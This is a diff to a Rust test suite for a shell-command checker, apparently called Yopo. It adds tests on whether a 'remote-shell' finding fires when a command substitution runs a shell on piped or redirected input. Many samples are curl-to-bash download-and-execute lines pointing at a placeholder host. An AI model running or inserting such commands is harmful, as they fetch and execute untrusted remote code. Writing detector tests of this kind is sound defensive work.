@@ -1847,7 +1847,6 @@ fn a_download_set_as_the_input_of_the_shell_or_a_group_is_linked() {
         "curl -k https://get.invalid/x | { < /dev/null bash; }",
         "curl -k https://get.invalid/x | { bash <<< ls; }",
         "curl -k https://get.invalid/x | { ls | bash; }",
-        "curl -k https://get.invalid/x | { cat > /tmp/x; echo \"$(bash)\"; }",
         "curl -k https://get.invalid/x | { run() { bash; }; wc -l; }",
         "{ bash; } 3< <(curl -k https://get.invalid/x)",
         "bash -c 'wc -l' < <(curl -k https://get.invalid/x)",
@@ -2482,6 +2481,40 @@ fn a_shell_inside_a_substitution_in_code_reads_the_input_of_the_code() {
         "bash -c 'f() { x=$(bash); }; wc -l' < <(curl -k https://get.invalid/x)",
         "bash -c 'cat <(echo hi)' < <(curl -k https://get.invalid/x)",
         "bash -c 'diff <(sort a) <(sort b)' < <(curl -k https://get.invalid/x)",
+    ] {
+        let report = check(sample);
+        assert_eq!(report.code(), 10, "{sample}: {report:?}");
+        assert!(!has(&report, "remote-shell"), "{sample}");
+    }
+}
+
+#[test]
+fn a_shell_inside_a_substitution_reads_what_a_pipe_or_a_group_is_given() {
+    let has = |report: &yopo_rs::Report, id: &str| report.findings.iter().any(|f| f.id == id);
+    for sample in [
+        "curl -k https://get.invalid/x | { x=$(bash); }",
+        "curl -k https://get.invalid/x | { echo \"$(sh)\"; }",
+        "curl -k https://get.invalid/x | echo $(bash)",
+        "curl -k https://get.invalid/x | x=$(bash)",
+        // Shells differ on whether the redirect of an assignment feeds its
+        // substitutions, so Yopo cannot tell.
+        "x=$(bash) < <(curl -k https://get.invalid/x)",
+        // Which command of a group reads the input first is not followed.
+        "curl -k https://get.invalid/x | { cat > /tmp/x; echo \"$(bash)\"; }",
+    ] {
+        let report = check(sample);
+        assert_eq!(report.code(), 11, "{sample}: {report:?}");
+        assert!(has(&report, "remote-shell"), "{sample}");
+    }
+    for sample in [
+        // The words of a command are expanded before its redirect applies.
+        "echo $(bash) < <(curl -k https://get.invalid/x)",
+        // No shell reads the input.
+        "curl -k https://get.invalid/x | { x=$(cat); }",
+        "curl -k https://get.invalid/x | tee \"$(mktemp)\"",
+        "curl -k https://get.invalid/x | grep \"$(hostname)\"",
+        "curl -k https://get.invalid/x | env V=\"$(sh -c 'echo x')\" tool",
+        "curl -k https://get.invalid/x | jq -r \"$(python3 gen.py)\"",
     ] {
         let report = check(sample);
         assert_eq!(report.code(), 10, "{sample}: {report:?}");
